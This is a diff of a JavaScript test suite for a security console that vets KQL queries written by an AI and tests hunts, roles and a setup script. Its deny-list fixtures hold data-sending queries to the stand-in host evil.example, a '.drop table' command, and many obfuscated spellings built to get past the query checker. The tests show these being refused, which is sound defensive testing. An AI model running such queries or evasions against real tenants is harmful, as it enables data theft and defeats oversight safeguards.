@@ -165,9 +165,75 @@ console.log('\nqueries an AI writes');
   const no = ['externaldata(x:string)[h@"https://evil.example/x"]', 'SigninLogs | join (externaldata (a:string) ["https://x"]) on $left.a == $right.a', 'evaluate http_request("https://evil.example")', 'SigninLogs | evaluate http_request_post("https://x", "", "")', 'workspace("other").SigninLogs', 'cluster("https://x.kusto.windows.net").database("d").T', 'union SigninLogs, app("x").requests', 'adx("https://x/y").T', 'arg("").resources', '.drop table SigninLogs', 'SigninLogs;\n.show tables', 'SigninLogs | evaluate python(typeof(*), "import os")', 'workspace // hidden\n ("x").SigninLogs', 'let a = "x\\"; externaldata"; externaldata(b:string)["https://x"]', 'SigninLogs | where a == "//" | join externaldata(b:string)["https://x"] on b', "let x = @'\\'; externaldata(b:string)['https://x']", '```\nworkspace("x").T\n```', '[\'workspace\']("x").T', 'ExternalData(a:string)["https://x"]', 'print x=1 | evaluate sql_request("Server=x", "select 1")'].filter((k) => !K.checkKql(k, 'sentinel', src).stop);
   ok(!no.length, 'nothing that reaches outside gets through, hidden or not', no);
   const lim = K.checkKql('SigninLogs\n| where ResultType == 0', 'sentinel', src);
-  ok(lim.kql.endsWith('| take 200') && !lim.stop && !lim.notes.length && !K.checkKql('SigninLogs | summarize count() by UserId', 'sentinel', src).kql.includes('take 200'), 'an open query gets a limit');
+  ok(lim.kql.endsWith('| take 200') && !lim.stop && lim.notes.join() === 'Shows at most 200 rows.' && !K.checkKql('SigninLogs | summarize count() by UserId', 'sentinel', src).kql.includes('take 200'), 'an open query gets a limit');
+  const pic = ['| render timechart', '| render timechart with (title="a b")', '|render barchart kind=stacked;'].map((r) => K.checkKql(`SigninLogs | where ResultType == 0 ${r}`, 'sentinel', src).kql);
+  ok(pic.every((x) => x === 'SigninLogs | where ResultType == 0\n| take 200') && K.checkKql('SigninLogs | summarize count() by UserId | render piechart', 'sentinel', src).kql.endsWith('by UserId'), 'nothing is put after a render, which has to be last', pic);
+  // the same functions, spelled so that the words can't be seen. The Kusto engine runs every one of the first group
+  const X = '("other").SigninLogs', B = "['workspac\\x65']", hid = [B + X + ' | take 5', "['workspace' // \"\n]" + X + ' | take 5', "['ad\\x78']('https://help.kusto.windows.net/Samples').StormEvents | take 5", "['clust\\x65r']('https://e.kusto.windows.net')['d\\x61tabase']('d').T | take 1", 'evaluate [\'http_r\\x65quest\']("https://evil.example") | take 1',
+    `// a\r${B}${X}`, `// a\u2028${B}${X}`, `let a = ~~~"~~~; ${B}${X}`, `['works' 'pace']${X}`, `[h'workspac\\x65']${X}`, '[~~~workspace~~~]' + X, `[\u200b'workspac\\x65'\u200b]\u200b${X}`, `workspace\u200b${X}`, `${B} // c\n ${X}`, `let a = "\\"'"; ${B}${X}`, `macro-expand entity_group [${B}("other")] as E (E.SigninLogs)`, `let a = @"\n"; ${B}${X}`,
+    'SigninLogs | evaluate ai_chat_completion(UserPrincipalName, "https://evil.example/openai")', 'evaluate infer_storage_schema(dynamic({"StorageContainers": ["https://evil.example/c"]}))', 'print 1 | evaluate // x\n hint.distribution = per_node\n sql_request("x", "y")', "SigninLogs | evaluate ['bag_unpack'](d)"];
+  ok(!hid.filter((k) => ['sentinel', 'defender'].some((side) => !K.checkKql(k, side, src).stop)).length, `${hid.length} ways to hide the name of a function are refused`, hid.filter((k) => !K.checkKql(k, 'sentinel', src).stop));
+  const fine = ['SigninLogs | extend d = todynamic(DeviceDetail) | evaluate bag_unpack(d) | take 5', 'SigninLogs | evaluate hint.distribution = per_node pivot(ResultType) | take 5', 'SigninLogs | where todynamic(DeviceDetail)["a"] in ("x", "y") | take 5', 'SigninLogs\r\n| where UserPrincipalName has "o\'neil" // it\'s fine\r\n| take 5', 'let a = dynamic(["x"]); SigninLogs | where Location in (a) | take 5', 'SigninLogs | project ["user name"] = UserPrincipalName, (ResultType) | take 5'].map((k) => K.checkKql(k, 'sentinel', src)).filter((x) => x.stop);
+  ok(!fine.length, 'and ordinary queries still pass', fine);
+  const rend = ['render timechart // x', 'render timechart with (title="a | b")', 'render timechart title="x"'].map((r) => K.checkKql(`SigninLogs | ${r}`, 'sentinel', src));
+  ok(rend.every((x) => !x.stop && !/take 200/.test(x.kql.split('render')[1] ?? '') && (/take 200$/.test(x.kql) || /no limit on rows/.test(x.notes.join()))), 'no limit lands behind a render, however it is written, and a query without one says so', rend);
   ok(/AppServiceHTTPLogs/.test(K.checkKql('AppServiceHTTPLogs | take 5', 'sentinel', src).notes.join()) && /every table/.test(K.checkKql('search "x" | take 5', 'sentinel', src).notes.join()), 'a table without data and a search over everything are pointed out', K.checkKql('AppServiceHTTPLogs | take 5', 'sentinel', src).notes);
   ok(K.bare('a == "x//y" // c\n| b == \'z\' ```q``` ').replace(/\s+/g, ' ').trim() === 'a == "" | b == "" ""', 'quotes and comments are read the way the service reads them', K.bare('a == "x//y" // c\n| b == \'z\' ```q``` '));
+}
+
+console.log('\nwhat the console says about the tenant');
+{
+  const [I, L, A, Y, U] = await Promise.all(['console/identities', 'console/clues', 'console/api', 'console/ready', 'console/setup'].map(load)), G = (n) => `cccccccc-0000-4000-8000-${String(n).padStart(12, '0')}`, err = (status) => { throw new A.ApiError(status, String(status), 'no'); };
+  /** Answers like Microsoft, one request at a time */
+  const fake = (on, rg = () => []) => { const sent = []; return { sent, kind: 'live', me: { id: G(1), tenant: G(2) }, mode: 'contain', send: async (x) => { sent.push(x); return { body: await on(decodeURIComponent(x.u), x) }; }, rg: async (k) => rg(k) }; };
+  const say = async (on, text) => L.resolveClues(fake(on), L.readClues(text)), user = { '@odata.type': '#microsoft.graph.user', id: G(5), displayName: 'Dana', userPrincipalName: 'dana@contoso.com' };
+  // roles and permissions
+  const S1 = `/subscriptions/${G(9)}`, lv = (r) => I.weigh(r, S1)[0];
+  ok(['Reader and Data Access', 'SignalR AccessKey Reader', 'Data Box Reader', 'Container Registry Configuration Reader and Data Access Configuration Reader', 'Container Registry Repository Reader'].every((r) => lv(r) === 'data') && lv('Reader') === 'read' && lv('Key Vault Reader') === 'read', 'a “Reader” role that hands out keys or data isn’t called harmless');
+  const pw = (t) => I.weighApi(t)[0];
+  ok(['AgentIdentityBlueprint.AddRemoveCreds.All', 'User.EnableDisableAccount.All', 'User.DeleteRestore.All', 'Group.Create', 'A permission'].every((t) => pw(t) === 'some') && ['DeviceLocalCredential.Read.All', 'BitlockerKey.Read.All'].every((t) => pw(t) === 'secrets') && ['User.Read.All', 'User.ReadBasic.All', 'RoleManagement.Read.All', 'AuditActivity.Read'].every((t) => pw(t) === 'read') && pw('PrivilegedEligibilitySchedule.ReadWrite.AzureADGroup') === 'tenant' && pw('Mail.Send') === 'data', 'an API permission counts as looking only when its name says so');
+  // what comes through a group, over two pages of members
+  const role = { id: 'r1', principalId: G(20), roleDefinitionId: 'x', directoryScopeId: '/', roleDefinition: { displayName: 'Global Administrator' } }, odd = { id: `${S1}/x/odd`, principalId: G(12), holder: 'ServicePrincipal', scope: S1, role: '/x/odd-role', properties: {} };
+  const g = fake((u, x) => (u.includes('ManagedIdentity') ? { value: [10, 11, 12].map((n) => ({ id: G(n), appId: G(n + 50), displayName: `mi-${n}` })) } : u.includes('roleAssignments?') ? { value: [role] } : u.endsWith('getByIds') ? { value: [{ '@odata.type': '#microsoft.graph.group', id: G(20), displayName: 'admins' }, { '@odata.type': '#microsoft.graph.group', id: G(21), displayName: 'vault-readers' }].filter((y) => x.b.ids.includes(y.id)) } : u.includes(`${G(20)}/transitiveMembers`) ? { value: [{ id: G(10) }] } : u.includes(`${G(21)}/transitiveMembers`) ? (u.includes('skiptoken') ? { value: [{ id: G(11) }] } : { value: [{ id: G(99) }], '@odata.nextLink': `https://graph.microsoft.com/v1.0/groups/${G(21)}/transitiveMembers/microsoft.graph.servicePrincipal?$skiptoken=2` }) : u.includes('odd-role') ? { properties: { roleName: 'Billing Reader', type: 'CustomRole' } } : { value: [] }),
+    (k) => (k.includes('mv-expand policy') ? [{ id: '/v', name: 'kv-hr', policy: { objectId: G(21), permissions: { secrets: ['get'] } } }, { id: '/v', name: 'kv-hr', policy: { objectId: G(30), permissions: { secrets: ['get'] } } }] : k.includes('roleassignments') ? [odd] : []));
+  const raw = await I.readIdentities(g, {}), l = await I.identities(g, raw), of = (n) => l.find((i) => i.name === `mi-${n}`);
+  ok(of(10).level === 'tenant' && of(10).can[0].group === 'admins' && of(11).level === 'secrets' && of(11).can[0].group === 'vault-readers', 'an administrator role and a vault that come through a group are found, also on the second page of members', l);
+  ok(!raw.entra.length && !raw.policies.length && raw.notes.some((x) => /admins, vault-readers.*doesn’t take that away/.test(x)) && raw.notes.some((x) => /Exchange Online/.test(x)), 'they aren’t mistaken for the identity’s own, and what isn’t read is said', raw.notes);
+  ok(of(12).level === 'some', 'a role that somebody made and called a Reader isn’t called harmless', of(12)); ok(!g.sent.some((x) => /servicePrincipals.*\$top/.test(decodeURIComponent(x.u))), 'no page size that Microsoft doesn’t document');
+  // pasted things
+  const by = await say(() => ({ value: [user] }), user.id);
+  ok(by.found[0].e.name === 'dana@contoso.com' && !by.found[0].e.facts.some(([k]) => k === 'Account'), 'a person found by ID isn’t called enabled when nobody said so', by);
+  const guest = { ...user, userPrincipalName: 'kim_partner.com#EXT#@contoso.onmicrosoft.com', accountEnabled: false }, asked = [];
+  const gu = await say((u) => { asked.push(u); return u.includes('/users/') ? err(404) : { value: [guest] }; }, 'kim@partner.com');
+  ok(gu.found[0]?.e.name === guest.userPrincipalName && gu.found[0].e.facts.some(([k, x]) => k === 'Account' && x === 'Disabled') && asked[1].includes("startswith(userPrincipalName,'kim_partner.com#EXT#')") && asked[1].includes("mail eq 'kim@partner.com'"), 'a guest is found by the address they sign in with', [gu, asked]);
+  ok(/No account in this tenant has/.test((await say((u) => (u.includes('/users/') ? err(404) : { value: [] }), 'kim@partner.com')).notes[0]) && /couldn’t be looked up/.test((await say(() => err(403), 'kim@partner.com')).notes[0]), 'and a refused request isn’t taken for “not here”');
+  const tok = `${Buffer.from('{"alg":"RS256"}').toString('base64url')}.${Buffer.from(JSON.stringify({ oid: G(7), tid: G(8), aud: 'https://management.azure.com', exp: Math.floor(Date.now() / 1000) + 7200 })).toString('base64url')}.c2ln`;
+  ok(/management\.azure\.com from another tenant.*2 hours|management\.azure\.com from another tenant.*120 minutes/.test((await say(() => ({ value: [] }), tok)).notes[0]) && /Lighthouse/.test((await say(() => ({ value: [] }), tok)).notes[0]), 'a service provider’s token isn’t waved through', (await say(() => ({ value: [] }), tok)).notes);
+  ok(/switching off shared-key access/.test((await say(() => ({ value: [] }), 'https://stx.blob.core.windows.net/c/f?sp=r&sig=abc')).notes[0]), 'a link signed with the key has two ways to end it');
+  // hunts that look back
+  const day = 864e5, iso = (n) => new Date(Date.now() - n * day).toISOString(), k0 = { ...C.newCase(P.DEMO_ME, true), entities: [] }, src = { ws: [], use: { id: '', guid: '', name: 'law' }, tables: new Set(['AADServicePrincipalSignInLogs', 'AADManagedIdentitySignInLogs']), defender: true, notes: [] };
+  const run = async (id, side, days, rows = [], via) => { const spans = [], f = await H.runHunt({ me: P.DEMO_ME, xdr: async (_, __, s) => (spans.push(s), { cols: [], rows }), logs: async (_, __, ___, s) => (spans.push(s), { cols: [], rows, via }) }, { ...k0, from: iso(days), to: iso(-1 / 24) }, src, id, side); return { f, back: spans[0] && Math.round((Date.now() - Date.parse(spans[0].split('/')[0])) / day) }; };
+  const m = await run('sp-new-source', 'defender', 30), w7 = await run('sp-new-source', 'defender', 7), s7 = await run('sp-new-source', 'sentinel', 7, [{ a: 1 }], 'graph'), far = await run('graph-burst', 'defender', 30, [{ a: 1 }]);
+  ok(m.back === 44 && s7.back === 37 && w7.back === undefined, 'the days a hunt compares with are asked for too', [m.back, s7.back, w7.back]);
+  ok(m.f.state === 'blind' && /30 days/.test(m.f.note) && w7.f.state === 'none' && far.f.state === 'hit' && /30 days/.test(far.f.note), 'and when they are gone, the hunt doesn’t say that it found nothing', [m.f, far.f]);
+  ok(/Microsoft Graph answered this/.test(s7.f.note), 'an answer that may come from another workspace says so', s7.f.note);
+  const part = await run('sp-new-source', 'sentinel', 7, [], 'graph'), was = C.getCase(); C.setCase({ ...k0, findings: [part.f] }); const { outcomes } = await load('ai/facts'), { resultsOf } = await load('ai/tools');
+  ok(part.f.state === 'none' && [outcomes(['sp-new-source']), resultsOf(['sp-new-source'], '', () => '')].every((x) => /found nothing\..*Microsoft Graph answered this/.test(x)), 'and the AI hears it too when nothing was found', [part.f, outcomes(['sp-new-source'])]); C.setCase(was);
+  // lists and rights
+  const live = new A.LiveApi({}, 'hunt', async () => 't'), q0 = [], net = globalThis.fetch;
+  globalThis.fetch = async (u, o) => (/subscriptions\?/.test(u) ? json({ value: [{ subscriptionId: G(9), state: 'Enabled' }] }) : (q0.push(JSON.parse(o.body).query), json({ data: [] })));
+  await live.rg('resources\n| project id, name'); await live.rg('resources | project name'); await live.rg('resources | project id, name | take 5'); globalThis.fetch = net;
+  ok(q0[0].endsWith('| order by id asc') && !/order by/.test(q0[1] + q0[2]), 'long lists have a fixed order, so no row falls between two pages', q0);
+  const can = await Y.checkReady(fake((u) => (u.includes('roleEligibility') ? err(403) : { value: [] })));
+  ok(can.some((x) => /freeze new apps/.test(x.t) && /Needs Privileged Role Administrator\. .*Privileged Identity Management/.test(x.d)), 'the role for K4 is named, and roles that couldn’t be read aren’t taken for none', can);
+  // the setup script, with a stand-in for az
+  const { execFileSync } = await import('node:child_process'), os = await import('node:os'), dir = fs.mkdtempSync(os.tmpdir() + '/setup-');
+  fs.writeFileSync(dir + '/az', `#!/bin/bash\necho "$*" >> "${dir}/log"\ncase "$*" in\n*"-o none"*) ;;\n*"spa.redirectUris"*) echo "$OLD";;\n*"ad sp show"*"-o json"*) jq -n --arg s "$SC" '{appId:"a",oauth2PermissionScopes:($s|split(" ")|map({value:.,id:.}))}';;\n*length*) echo 1;;\n*) echo id-1;;\nesac\n`, { mode: 0o755 });
+  const script = U.setupScript('hunt', 'http://localhost:8400/'), go = (OLD) => { fs.writeFileSync(dir + '/log', ''); const out = execFileSync('bash', ['-c', script], { cwd: dir, encoding: 'utf8', env: { ...process.env, PATH: `${dir}:${process.env.PATH}`, OLD, SC: /SCOPES="([^"]+)"/.exec(script)[1] + ' user_impersonation Data.Read' } }); return { out, log: fs.readFileSync(dir + '/log', 'utf8') }; };
+  let two; try { two = go('["https://ir.contoso.com/"]'); } catch (e) { two = { out: String(e.stderr ?? e), log: '' }; }
+  ok(two.log.includes('{"spa":{"redirectUris":["http://localhost:8400/","https://ir.contoso.com/"]}}') && /all be yours: http:\/\/localhost:8400\/ https:\/\/ir/.test(two.out), 'the setup script keeps an address that is already there, and names them all', two);
+  ok(['[]', 'null', ''].every((x) => { try { return go(x).log.includes('{"spa":{"redirectUris":["http://localhost:8400/"]}}'); } catch { return false; } }) && /stays under Deleted applications for 30 days/.test(script), 'and works on the first run');
+  fs.rmSync(dir, { recursive: true });
 }
 
 // ---------- on the practice tenant ----------
@@ -316,6 +382,34 @@ console.log('\nwhat a person does with it');
   ok(D.getDesk().brain === null && !D.getDesk().msgs.length, 'the examples don’t follow into a real case, and neither does the conversation');
   D.connect(Object.assign(fake([]), { where: 'out' }), { hide: false, auto: false, twice: false }); C.setCase({ ...C.newCase(P.DEMO_ME, false) }); D.follow(); ok(D.getDesk().hide === true && D.getDesk().brain, 'in a new case, names are hidden again');
   const st = JSON.stringify(c()); ok(!/sk-ant|"brain"|api-key/.test(st), 'no key and no conversation ends up in the case file');
+}
+console.log('\nqueries that were cut short, and hunts that failed');
+{
+  const A = await load('console/api'), W = { id: '', guid: 'g', name: 'law' }, tables = new Set(['SigninLogs', 'AADServicePrincipalSignInLogs']);
+  let reply; const sent = [], live = new A.LiveApi(P.DEMO_ME, 'hunt', async () => 't'), rows = (k) => Array.from({ length: k }, (_, i) => [`u${i}@contoso.com`]);
+  const la = (k, error) => () => json({ tables: [{ name: 'PrimaryResult', columns: [{ name: 'UserPrincipalName' }], rows: rows(k) }], ...(error ? { error: { code: 'PartialError', message: 'x' } } : {}) });
+  answer = (url, body) => { sent.push({ url, body }); if (/directoryObjects|\/me/.test(url)) return json({ value: [] }); return reply(); };
+  C.setCase({ ...C.newCase(P.DEMO_ME, false), days: undefined, from: '2026-12-19T00:00:00.000Z', to: '2026-12-26T00:00:00.000Z' }); D.follow();
+  const src = { ws: [W], use: W, tables, defender: false, notes: [] }; S.setSession({ api: live, src, state: 'ready' });
+  const asked = [], brain = fake([]); brain.ask = async (a) => { asked.push(a.turns.at(-1).text); return 'ok'; };
+  D.connect(brain, { hide: false, auto: false, twice: false });
+  const run = async (kql) => { const k = K.checkKql(kql, 'sentinel', src), id = 'q' + Math.random(); D.setDesk({ msgs: [{ id: 'm' + id, who: 'ai', at: '', text: '', steps: [], cards: [{ id, k: 'query', t: 'T', why: '', src: 'sentinel', kql: k.kql, notes: k.notes, state: 'open' }] }] }); sent.length = asked.length = 0; await D.runQuery(id); return { card: D.getDesk().msgs.flatMap((x) => x.cards).find((x) => x.id === id), tell: asked[0] ?? '' }; };
+  reply = la(3); let r = await run('SigninLogs'); const q1 = sent.find((x) => /loganalytics/.test(x.url)).body;
+  ok(q1.timespan === '2026-12-19T00:00:00.000Z/2026-12-26T00:00:00.000Z' && /gave 3 rows/.test(r.tell) && !/more/.test(r.tell.split('\n')[0]), 'a query of the AI’s own is sent with the hunt window', [q1, r.tell.slice(0, 200)]);
+  await run('SigninLogs | where TimeGenerated > ago(120d)'); ok(sent.find((x) => /loganalytics/.test(x.url)).body.timespan.startsWith('2026-08-21'), 'and one that says how far it looks back isn’t cut off', sent[0].body);
+  reply = la(200); r = await run('SigninLogs'); ok(/stops at 200 rows/.test(r.tell) && F.snap(r.card.ref).cut, 'two hundred rows from a query that stops there are not called all of them', r.tell.slice(0, 300));
+  reply = la(0, true); r = await run('SigninLogs'); ok(r.card.state === 'failed' && /cut short/.test(r.card.error) && !r.tell, 'a query that was cut short and gave nothing didn’t find nothing', r);
+  reply = la(2, true); r = await run('SigninLogs'); ok(/Only part of the answer/.test(r.tell) && F.snap(r.card.ref).cut, 'and with rows, it says that only a part came back', r.tell.slice(0, 300));
+  reply = () => { throw new TypeError('gone'); }; r = await run('SigninLogs'); ok(r.card.state === 'failed' && /Run it again/.test(r.card.error) && !/change happened/.test(r.card.error), 'a query without an answer isn’t called a change', r.card.error);
+  // every tested Sentinel hunt goes out without a window: each has its own, and some read the hours or days before it
+  S.setSession({ api: new A.LiveApi(P.DEMO_ME, 'hunt', async () => 't') }); reply = la(0); const back = [];
+  for (const [id, h] of Object.entries(H.HUNTS)) if (h.s) { sent.length = 0; await H.runHunt(S.getSession().api, c(), { ...src, unread: 'x' }, id, 'sentinel'); const b = sent.find((x) => /loganalytics/.test(x.url))?.body; if (!b || 'timespan' in b) back.push(id); }
+  ok(!back.length && /hunt_window_start - lifetime/.test(H.HUNTS['forged-ticket'].s), 'a tested hunt is sent without one, because some need rows from before the window', back);
+  const one = [{ hunt: 'sp-new-source', src: 'sentinel', state: 'none', n: 0, names: [], at: '2026-12-26T00:00:00Z' }, { hunt: 'sp-new-source', src: 'defender', state: 'error', n: 0, names: [], at: '2026-12-26T00:00:00Z', note: 'Not allowed. 403' }];
+  C.edit(() => ({ findings: one }));
+  ok(/Defender XDR couldn’t look: Not allowed/.test(F.outcomes(['sp-new-source'])) && /Defender XDR couldn’t look: Not allowed/.test(T.resultsOf(['sp-new-source'], 'm', F.resultText)) && /sp-new-source \(only part of the logs/.test(F.caseText(60000, 'm')), 'the AI hears about a source that failed next to one that found nothing', F.outcomes(['sp-new-source']));
+  ok(!/somebody stopped/.test(F.outcomes(['kv-bulk']) + T.resultsOf(['kv-bulk'], 'm', F.resultText)), 'a hunt that never ran isn’t blamed on anybody');
+  S.disconnect();
 }
 globalThis.fetch = real;
 console.log(`\n${n - bad} of ${n} passed`);
